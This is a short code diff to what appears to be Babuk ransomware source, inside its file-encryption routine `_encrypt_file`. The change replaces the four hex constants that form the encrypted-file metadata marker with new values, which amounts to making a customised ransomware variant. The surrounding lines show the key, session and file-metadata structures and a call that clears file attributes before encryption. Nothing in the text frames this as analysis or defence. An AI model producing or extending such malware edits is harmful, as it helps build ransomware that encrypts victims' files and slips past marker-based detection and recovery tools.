@@ -157,10 +157,10 @@ void _encrypt_file(WCHAR* filePath) {
     BABUK_KEYS babuk_keys;
     BABUK_SESSION babuk_session;
     BABUK_FILEMETA babuk_meta;
-    babuk_meta.flag1 = 0x6420676e756f6863;
-    babuk_meta.flag2 = 0x6b6f6f6c20676e6f;
-    babuk_meta.flag3 = 0x6820656b696c2073;
-    babuk_meta.flag4 = 0x2121676f6420746f;
+    babuk_meta.flag1 = 0x4d4f4e4559414b53;
+    babuk_meta.flag2 = 0x2121323032365f31;
+    babuk_meta.flag3 = 0x5f5245564f434552;
+    babuk_meta.flag4 = 0x2121584f424f4b;
 
     SetFileAttributesW(filePath, FILE_ATTRIBUTE_NORMAL);
 
